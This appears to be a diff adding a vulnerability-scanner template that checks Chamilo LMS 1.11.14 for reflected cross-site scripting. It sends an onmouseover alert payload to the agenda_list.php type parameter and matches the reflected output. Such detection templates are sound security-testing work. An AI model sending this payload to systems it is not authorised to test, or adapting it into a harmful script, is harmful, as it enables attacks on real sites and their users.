@@ -1,0 +1,27 @@
+id: chamilo-lms-xss
+info:
+  name: Chamilo LMS 1.11.14 Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - chamilo
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/main/calendar/agenda_list.php?type=xss"+onmouseover=alert(document.domain)+"'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - agenda_js.php?type=xss" onmouseover=alert(document.domain)
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
